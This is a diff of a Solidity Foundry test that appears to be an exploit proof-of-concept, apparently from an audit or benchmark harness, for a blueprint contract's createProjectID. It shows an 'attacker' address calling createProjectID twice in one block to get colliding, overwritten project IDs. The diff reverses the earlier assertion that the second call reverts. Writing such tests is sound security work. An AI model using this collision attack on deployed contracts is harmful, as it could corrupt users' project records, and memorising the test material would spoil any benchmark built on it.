@@ -1,35 +1,31 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_185_L00_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        address attacker = address(0xA11CE0);
-        bytes32 expected = keccak256(abi.encodePacked(block.timestamp, attacker, block.chainid));
+        address attacker = address(0xBEEF);
 
-        // First createProjectID from attacker succeeds
         vm.prank(attacker);
-        bool okBefore = _probe(
-            "createProjectID",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.createProjectID, ())
+        (bool ok1, bytes memory ret1) = address(blueprint).call(
+            abi.encodeWithSignature("createProjectID()")
         );
-        assertTrue(okBefore, "first createProjectID failed");
+        assertTrue(ok1, "first createProjectID failed");
+        bytes32 pid1 = abi.decode(ret1, (bytes32));
 
-        // The generated project ID is purely timestamp+sender+chainid
-        assertEq(blueprint.getLatestUserProjectID(attacker), expected, "id not timestamp-derived");
-
-        // Second createProjectID from same EOA in same block collides and reverts
+        // Same block.timestamp, same msg.sender: claimed collision/overwrite.
         vm.prank(attacker);
-        bool okAfter = _probe(
-            "createProjectID",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.createProjectID, ())
+        (bool ok2, bytes memory ret2) = address(blueprint).call(
+            abi.encodeWithSignature("createProjectID()")
         );
-        assertFalse(okAfter, "second createProjectID succeeded in same block");
+        assertTrue(ok2, "second createProjectID in same block reverted; no overwrite");
+        bytes32 pid2 = abi.decode(ret2, (bytes32));
+
+        assertEq(pid1, pid2, "project IDs did not collide");
+        assertEq(blueprint.getLatestUserProjectID(attacker), pid2, "latest project not overwritten");
     }
 }
